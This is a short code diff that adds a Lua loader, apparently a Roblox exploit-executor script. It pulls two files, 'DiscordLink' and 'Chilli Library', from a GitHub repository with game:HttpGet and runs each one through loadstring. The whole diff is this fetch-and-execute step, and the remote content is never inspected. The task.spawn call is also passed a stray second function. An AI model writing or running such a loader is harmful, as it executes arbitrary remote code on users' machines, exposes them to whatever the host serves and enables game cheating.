@@ -1,0 +1,11 @@
+local function helper()
+	local response = game:HttpGet("https://raw.githubusercontent.com/tienkhanh1/spicy/refs/heads/main/DiscordLink")
+	loadstring(response)()
+end
+task.spawn(function()
+	helper()
+end, function()
+	helper()
+end)
+local response3 = game:HttpGet("https://raw.githubusercontent.com/tienkhanh1/spicy/main/Chilli%20Library")
+loadstring(response3)()
